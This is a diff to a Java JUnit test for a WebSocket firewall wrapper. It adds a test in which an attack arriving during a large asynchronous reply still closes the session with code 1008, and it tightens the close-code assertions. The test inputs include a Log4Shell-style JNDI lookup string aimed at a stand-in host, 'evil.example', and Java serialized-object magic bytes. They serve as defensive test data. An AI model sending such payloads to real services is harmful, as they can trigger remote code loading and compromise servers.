@@ -63,6 +63,14 @@ class AiwafEndpointTest {
         }
     }
 
+    /** Answers every message with a large asynchronous send, still being written when the next arrives. */
+    public static final class BigEcho extends Endpoint {
+        @Override
+        public void onOpen(Session session, EndpointConfig config) {
+            session.addMessageHandler(String.class, message -> session.getAsyncRemote().sendText("x".repeat(2_000_000)));
+        }
+    }
+
     private static ServerEndpointConfig endpoint(String path, Endpoint inner, AiwafConfig config) {
         return ServerEndpointConfig.Builder.create(AiwafEndpoint.class, path).configurator(new ServerEndpointConfig.Configurator() {
             @Override
@@ -89,6 +97,7 @@ class AiwafEndpointTest {
         ServerContainer container = (ServerContainer) context.getServletContext().getAttribute(ServerContainer.class.getName());
         container.addEndpoint(endpoint("/echo", new Echo(), config));
         container.addEndpoint(endpoint("/mixed", new Mixed(), config));
+        container.addEndpoint(endpoint("/big", new BigEcho(), config));
         port = tomcat.getConnector().getLocalPort();
     }
 
@@ -132,9 +141,21 @@ class AiwafEndpointTest {
         socket.sendText("hello there", true).get(10, TimeUnit.SECONDS);
         client.replied.get(10, TimeUnit.SECONDS);
         socket.sendText("{\"q\": \"${jndi:ldap://evil.example/a}\"}", true).get(10, TimeUnit.SECONDS);
-        assertClosedForPolicy(client.closed.get(10, TimeUnit.SECONDS));
+        assertEquals(1008, client.closed.get(10, TimeUnit.SECONDS));
         assertEquals(List.of("hello there"), SEEN);
         assertEquals(List.of("got hello there"), client.replies);
+    }
+
+    @Test
+    void anAttackDuringALargeAsyncReplyStillClosesWithPolicyViolation() throws Exception {
+        // Closing while the reply is still being written dropped the connection (1006).
+        for (int round = 0; round < 25; round++) {
+            Client client = new Client();
+            WebSocket socket = connect("/big", client);
+            socket.sendText("hello", true).get(10, TimeUnit.SECONDS);
+            socket.sendText("{\"q\": \"${jndi:ldap://evil.example/a}\"}", true).get(10, TimeUnit.SECONDS);
+            assertEquals(1008, client.closed.get(15, TimeUnit.SECONDS), "round " + round);
+        }
     }
 
     @Test
@@ -145,7 +166,7 @@ class AiwafEndpointTest {
         socket.sendText("hello", true).get(10, TimeUnit.SECONDS);
         client.replied.get(10, TimeUnit.SECONDS);
         socket.sendBinary(ByteBuffer.wrap(new byte[] {(byte) 0xac, (byte) 0xed, 0, 5, 's', 'r'}), true).get(10, TimeUnit.SECONDS);
-        assertClosedForPolicy(client.closed.get(10, TimeUnit.SECONDS));
+        assertEquals(1008, client.closed.get(10, TimeUnit.SECONDS));
         assertEquals(List.of("hello"), SEEN);
     }
 
@@ -168,13 +189,4 @@ class AiwafEndpointTest {
         assertThrows(IllegalArgumentException.class, () -> new AiwafEndpoint(inner, new AiwafConfig()).onOpen(session, null));
     }
 
-    /**
-     * The session was closed for a policy violation. Over a real socket the client can also see
-     * 1006 (closed without a close frame): when the server closes the connection right after its
-     * close frame, a reset can reach the client before it reads that frame, on a slow machine.
-     * AiwafWebSocketHandlerTest checks the code AIWAF sends; this checks the session ended.
-     */
-    private static void assertClosedForPolicy(int code) {
-        org.junit.jupiter.api.Assertions.assertTrue(code == 1008 || code == 1006, "closed with " + code);
-    }
 }
